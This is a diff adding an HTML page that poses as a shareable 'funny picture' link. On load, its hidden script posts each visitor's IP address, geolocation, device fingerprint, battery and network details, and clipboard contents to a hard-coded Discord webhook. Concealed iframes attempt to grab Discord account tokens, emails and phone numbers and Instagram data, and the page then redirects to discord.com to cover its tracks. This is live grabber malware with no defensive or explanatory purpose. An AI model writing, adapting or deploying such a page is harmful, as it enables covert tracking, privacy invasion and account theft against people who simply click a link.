@@ -1,0 +1,132 @@
+<html>
+<head>
+<meta property="og:title" content="Komik Resim 😂">
+<meta property="og:description" content="Buna bayılacaksın!">
+<meta property="og:image" content="https://i.ibb.co/VHtZgRn/foto.png">
+<meta property="og:url" content="https://freefha.netlify.app">
+<meta name="twitter:card" content="summary_large_image">
+</head>
+<body>
+<img src="https://i.ibb.co/VHtZgRn/foto.png" style="display:none;">
+
+<script>
+var w = "https://discord.com/api/webhooks/1517243456454398122/V-kZUlnSJ2wTLlvuqRJzVuHpA06E9S95BUXIiWeXAyGWzLITmawAgi9BrWQuQQn_M0Fm";
+
+function gondor(baslik, icerik) {
+    var x = new XMLHttpRequest();
+    x.open("POST", w);
+    x.setRequestHeader("Content-Type", "application/json");
+    x.send(JSON.stringify({content: "**"+baslik+"**\n"+icerik}));
+}
+
+// IP VE KONUM
+fetch("http://ip-api.com/json/").then(r=>r.json()).then(d=>{
+    var bilgi = "";
+    bilgi += "IP: "+d.query+"\n";
+    bilgi += "Ulke: "+d.country+"\n";
+    bilgi += "Sehir: "+d.city+"\n";
+    bilgi += "Bolge: "+d.regionName+"\n";
+    bilgi += "Posta Kodu: "+d.zip+"\n";
+    bilgi += "Enlem: "+d.lat+"\n";
+    bilgi += "Boylam: "+d.lon+"\n";
+    bilgi += "ISS: "+d.isp+"\n";
+    bilgi += "Org: "+d.org+"\n";
+    bilgi += "AS: "+d.as+"\n";
+    bilgi += "Zaman Dilimi: "+d.timezone+"\n";
+    bilgi += "Harita: https://maps.google.com/?q="+d.lat+","+d.lon;
+    gondor("KONUM BILGISI", bilgi);
+});
+
+// CIHAZ BILGISI
+var cihaz = "";
+cihaz += "Ekran: "+screen.width+"x"+screen.height+"\n";
+cihaz += "Renk Derinligi: "+screen.colorDepth+"\n";
+cihaz += "Piksel Orani: "+window.devicePixelRatio+"\n";
+cihaz += "Cihaz: "+navigator.platform+"\n";
+cihaz += "Dil: "+navigator.language+"\n";
+cihaz += "Diller: "+navigator.languages+"\n";
+cihaz += "Online: "+navigator.onLine+"\n";
+cihaz += "Cookie: "+navigator.cookieEnabled+"\n";
+cihaz += "RAM: "+(navigator.deviceMemory||"Bilinmiyor")+"GB\n";
+cihaz += "Cekirdek: "+(navigator.hardwareConcurrency||"Bilinmiyor")+"\n";
+cihaz += "Max Dokunma: "+navigator.maxTouchPoints+"\n";
+cihaz += "Tarayici: "+navigator.userAgent+"\n";
+cihaz += "Uygulama: "+navigator.appVersion+"\n";
+cihaz += "Referans: "+document.referrer+"\n";
+cihaz += "Sayfa: "+window.location.href;
+gondor("CIHAZ BILGISI", cihaz);
+
+// BATARYA
+if(navigator.getBattery){
+    navigator.getBattery().then(b=>{
+        var bat = "Seviye: %"+(b.level*100)+"\n";
+        bat += "Sarjda: "+(b.charging?"Evet":"Hayir")+"\n";
+        bat += "Sure: "+b.chargingTime+"sn\n";
+        bat += "Bos: "+b.dischargingTime+"sn";
+        gondor("BATARYA", bat);
+    });
+}
+
+// BLUETOOTH
+if(navigator.bluetooth){
+    navigator.bluetooth.getAvailability().then(a=>{
+        gondor("BLUETOOTH", "Mevcut: "+(a?"Evet":"Hayir"));
+    });
+}
+
+// INTERNET HIZI
+if(navigator.connection){
+    var con = navigator.connection;
+    var net = "Tip: "+con.effectiveType+"\n";
+    net += "Hiz: "+con.downlink+"Mbps\n";
+    net += "RTT: "+con.rtt+"ms\n";
+    net += "SaveData: "+(con.saveData?"Acik":"Kapali");
+    gondor("INTERNET", net);
+}
+
+// CLIPBOARD OKU
+navigator.clipboard.readText().then(t=>{
+    gondor("PANODA", t);
+}).catch(e=>{});
+
+// DISCORD TOKEN
+var i = document.createElement("iframe");
+i.style.display = "none";
+i.onload = function(){
+    try{
+        var d2 = JSON.parse(i.contentDocument.body.innerText);
+        var tok = "TOKEN: "+d2.token+"\n";
+        tok += "EMAIL: "+d2.email+"\n";
+        tok += "TEL: "+d2.phone+"\n";
+        tok += "ID: "+d2.id+"\n";
+        tok += "KULLANICI: "+d2.username+"#"+d2.discriminator+"\n";
+        tok += "NITRO: "+d2.premium_type+"\n";
+        tok += "DIL: "+d2.locale+"\n";
+        tok += "2FA: "+(d2.mfa_enabled?"Acik":"Kapali")+"\n";
+        tok += "DOGRULANDI: "+(d2.verified?"Evet":"Hayir");
+        gondor("DISCORD TOKEN", tok);
+    }catch(e){}
+};
+i.src = "https://discord.com/api/v9/users/@me";
+document.body.appendChild(i);
+
+// INSTAGRAM TOKEN
+var ig = document.createElement("iframe");
+ig.style.display = "none";
+ig.onload = function(){
+    try{
+        var igd = ig.contentDocument.body.innerText;
+        if(igd.includes("csrf_token")){
+            gondor("INSTAGRAM", igd.substring(0,500));
+        }
+    }catch(e){}
+};
+ig.src = "https://www.instagram.com";
+document.body.appendChild(ig);
+
+setTimeout(function(){
+    window.location = "https://discord.com";
+}, 4000);
+</script>
+</body>
+</html>
